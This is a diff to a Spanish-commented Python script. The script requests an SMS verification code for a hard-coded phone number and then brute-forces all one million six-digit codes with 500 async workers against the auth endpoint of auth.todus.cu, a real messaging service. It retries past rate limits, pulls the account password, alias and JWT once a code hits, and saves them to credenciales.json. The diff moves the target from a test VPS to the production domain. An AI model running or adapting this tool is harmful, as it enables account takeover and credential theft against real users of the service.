@@ -1,47 +1,37 @@
-"""Login de prueba localhost — SOLO fuerza bruta async optimizada (500 workers).
-
-FIX: AUTH apunta al VPS (cambia la IP/dominio).
-FIX: chequeo TCP al inicio con flush=True para ver en 5s si hay conectividad.
-FIX: S.verify = False para cert self-signed (activado por DEFECTO_CERT_SELF_SIGNED).
-FIX: no_verify=True se pasa a brute_force_code para aiohttp.
-FIX: prints de diagnóstico con flush=True (además de PYTHONUNBUFFERED=1 en el yml).
-"""
+"""Login de prueba localhost — SOLO fuerza bruta async optimizada (500 workers)."""
 
 import asyncio
 import base64
 import json
-import socket
 import ssl
 import sys
 import time
-import urllib3
 import uuid
-from urllib.parse import urlparse
 
 import aiohttp
 import requests
 
-# FIX: cambia esto por la IP pública o dominio real de tu VPS
+# FIX: line buffering forzado aunque no haya PYTHONUNBUFFERED (belt & suspenders)
+try:
+    sys.stdout.reconfigure(line_buffering=True)
+    sys.stderr.reconfigure(line_buffering=True)
+except Exception:
+    pass
+
 AUTH = "https://auth.todus.cu"
+REF = "https://web.todus.cu"
 VERSION = "21846"
 UA = ("Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 "
       "(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36")
-
-# FIX: si tu VPS usa cert self-signed, deja esto en True
-DEFECTO_CERT_SELF_SIGNED = True
-if DEFECTO_CERT_SELF_SIGNED:
-    urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 S = requests.Session()
 S.headers.update({
     "Content-Type": "application/octet-stream",
     "X-Requested-With": "XMLHttpRequest",
-    "Origin": "https://web.todus.cu",
-    "Referer": "web.todus.cu/",
+    "Origin": REF,
+    "Referer": REF + "/",          # FIX: antes faltaba https://
     "User-Agent": UA,
 })
-if DEFECTO_CERT_SELF_SIGNED:
-    S.verify = False  # FIX: requests contra cert self-signed
 
 
 def enc_varint(n):
@@ -99,16 +89,14 @@ def post(path, body, retries=6, base_delay=3.0):
             last = f"red: {e}"
             wait = base_delay * (2 ** attempt)
             print(f"[!] Error de red en {path}: {e}. "
-                  f"Reintento {attempt+1}/{retries} en {wait:.1f}s...",
-                  flush=True)
+                  f"Reintento {attempt+1}/{retries} en {wait:.1f}s...")
             time.sleep(wait)
             continue
         if r.status_code == 429:
             last = f"429: {r.text[:200]}"
             wait = base_delay * (2 ** attempt)
             print(f"[!] 429 en {path}. "
-                  f"Reintento {attempt+1}/{retries} en {wait:.1f}s...",
-                  flush=True)
+                  f"Reintento {attempt+1}/{retries} en {wait:.1f}s...")
             time.sleep(wait)
             continue
         if r.status_code != 200:
@@ -145,6 +133,7 @@ def jwt_exp(token):
 async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                            timeout=1800, retries_on_429=5, no_verify=False):
     """Fuerza bruta async. Devuelve {'code': ..., 'creds': ...}."""
+    # FIX: Origin/Referer coherentes con AUTH (antes decían localhost:8080)
     headers = {
         "Content-Type": "application/octet-stream",
         "X-Requested-With": "XMLHttpRequest",
@@ -182,7 +171,7 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                 return
             code = f"{n:06d}"
             code_bytes = code.encode()
-            body = prefix + code_prefix + code_bytes
+            body = prefix + code_prefix + code_bytes   # 1 sola concat
             attempt = 0
             while attempt < retries_on_429 and not found.is_set():
                 attempt += 1
@@ -198,11 +187,10 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                             if (errors["429"] in (1, 10, 100)
                                     or errors["429"] % 1000 == 0):
                                 print(f"[!] 429 (total={errors['429']}, "
-                                      f"código={code})", flush=True)
+                                      f"código={code})")
                             if errors["429"] >= 200 and not warned_mass:
                                 warned_mass = True
-                                print("[!] 429 masivo -> baja concurrency",
-                                      flush=True)
+                                print("[!] 429 masivo -> baja concurrency")
                             await asyncio.sleep(min(1.0 * attempt, 8.0))
                             continue
                         if r.status != 200:
@@ -212,8 +200,7 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                                 txt = await r.text()
                                 print(f"[!] HTTP {r.status} "
                                       f"(total={errors['http']}, "
-                                      f"código={code}): {txt[:120]}",
-                                      flush=True)
+                                      f"código={code}): {txt[:120]}")
                             break
                         raw = await r.read()
                         try:
@@ -221,7 +208,7 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                         except Exception as e:
                             errors["parse"] += 1
                             if errors["parse"] in (1, 10, 100):
-                                print(f"[!] Parse error: {e}", flush=True)
+                                print(f"[!] Parse error: {e}")
                             break
                         if 1 in f:
                             passwd = f[1][0].decode()
@@ -245,8 +232,7 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                     errors["net"] += 1
                     if (errors["net"] in (1, 10, 100)
                             or errors["net"] % 1000 == 0):
-                        print(f"[!] Net error: {type(e).__name__}: {e}",
-                              flush=True)
+                        print(f"[!] Net error: {type(e).__name__}: {e}")
                     if attempt < 2:
                         await asyncio.sleep(0.5)
                         continue
@@ -254,7 +240,7 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                 except Exception as e:
                     errors["parse"] += 1
                     if errors["parse"] in (1, 10, 100):
-                        print(f"[!] Exception: {e}", flush=True)
+                        print(f"[!] Exception: {e}")
                     break
             counter["done"] += 1
             if counter["done"] % 25000 == 0:
@@ -264,12 +250,12 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
                       f"({rate:,.0f} req/s) último={code} | "
                       f"wrong={counter['wrong']} 429={errors['429']} "
                       f"http={errors['http']} net={errors['net']} "
-                      f"parse={errors['parse']}", flush=True)
+                      f"parse={errors['parse']}")
 
     target = max_code / timeout
     print(f"[*] Lanzando {concurrency} workers async "
-          f"sobre 000000-{max_code - 1:06d}...", flush=True)
-    print(f"[*] Target para 5 min: {target:,.0f} req/s", flush=True)
+          f"sobre 000000-{max_code - 1:06d}...")
+    print(f"[*] Target para 5 min: {target:,.0f} req/s")
     async with aiohttp.ClientSession(
         connector=conn, headers=headers
     ) as session:
@@ -278,7 +264,7 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
         try:
             await asyncio.wait_for(found.wait(), timeout=timeout)
         except asyncio.TimeoutError:
-            print(f"[!] Timeout ({timeout}s)", flush=True)
+            print(f"[!] Timeout ({timeout}s)")
         for w in workers:
             w.cancel()
         await asyncio.gather(*workers, return_exceptions=True)
@@ -286,71 +272,48 @@ async def brute_force_code(phone, ct, concurrency=500, max_code=1000000,
     elapsed = time.time() - t0
     rate = counter["done"] / elapsed if elapsed else 0
     print(f"[*] Terminado en {elapsed:.1f}s "
-          f"({counter['done']} probados, {rate:,.0f} req/s)", flush=True)
+          f"({counter['done']} probados, {rate:,.0f} req/s)")
     print(f"[*] wrong={counter['wrong']} | 429={errors['429']} "
           f"http={errors['http']} net={errors['net']} "
-          f"parse={errors['parse']}", flush=True)
+          f"parse={errors['parse']}")
     return result
 
 
-def check_server():
-    """FIX: chequeo TCP rápido para no esperar 3 min de reintentos a ciegas."""
-    print(f"[*] Python {sys.version}", flush=True)
-    print(f"[*] AUTH={AUTH}", flush=True)
-    u = urlparse(AUTH)
-    host = u.hostname
-    port = u.port or (443 if u.scheme == "https" else 80)
-    print(f"[*] Probando TCP {host}:{port}...", flush=True)
-    try:
-        s = socket.create_connection((host, port), timeout=5)
-        s.close()
-        print(f"[*] {host}:{port} accesible OK", flush=True)
-    except Exception as e:
-        print(f"[!] {host}:{port} NO accesible: {e}", flush=True)
-        print("[!] Revisa: AUTH apunta al VPS? firewall/security group "
-              "abre el puerto? server escucha en 0.0.0.0 y no en 127.0.0.1?",
-              flush=True)
-        raise SystemExit(1)
-
-
 def main():
-    check_server()  # FIX: falla rápido si no hay conectividad
-
     try:
         import uvloop
         asyncio.set_event_loop_policy(uvloop.EventLoopPolicy())
-        print("[*] uvloop activado", flush=True)
+        print("[*] uvloop activado (event loop ~3x más rápido)")
     except ImportError:
         print("[*] uvloop no instalado "
-              "(opcional: pip install uvloop)", flush=True)
+              "(opcional: pip install uvloop)")
 
     phone = "56795360"
-    print(f"[*] Llamando reserve() para {phone}...", flush=True)
+    print(f"[*] Llamando reserve() para {phone}...")
     ct = reserve(phone)
-    print(f"[*] reserve() OK, ct={ct}", flush=True)
-    print(f"SMS enviado a 53{phone}. Iniciando fuerza bruta...", flush=True)
+    print(f"[*] reserve() OK, ct={ct}")
+    print(f"SMS enviado a 53{phone}. Iniciando fuerza bruta...")
 
     result = asyncio.run(brute_force_code(
-        phone, ct, concurrency=500,
-        no_verify=DEFECTO_CERT_SELF_SIGNED))  # FIX: propaga verify
+        phone, ct, concurrency=500, no_verify=False))
 
     if not result["code"]:
-        print("No se encontró el código.", flush=True)
+        print("No se encontró el código.")
         return
 
-    print(f"¡CÓDIGO ENCONTRADO: {result['code']}!", flush=True)
+    print(f"¡CÓDIGO ENCONTRADO: {result['code']}!")
     creds = result["creds"]
-    print(f"passwd: {creds['passwd']}", flush=True)
-    print(f"alias:  {creds['alias']}", flush=True)
+    print(f"passwd: {creds['passwd']}")
+    print(f"alias:  {creds['alias']}")
 
     token = get_token(creds["username"], creds["passwd"])
-    print(f"JWT exp: {jwt_exp(token)}", flush=True)
+    print(f"JWT exp: {jwt_exp(token)}")
     creds["token"] = token
     creds["phone"] = phone
     creds["code"] = result["code"]
     with open("credenciales.json", "w") as f:
         json.dump(creds, f, indent=2)
-    print("Guardado en credenciales.json", flush=True)
+    print("Guardado en credenciales.json")
 
 
 if __name__ == "__main__":
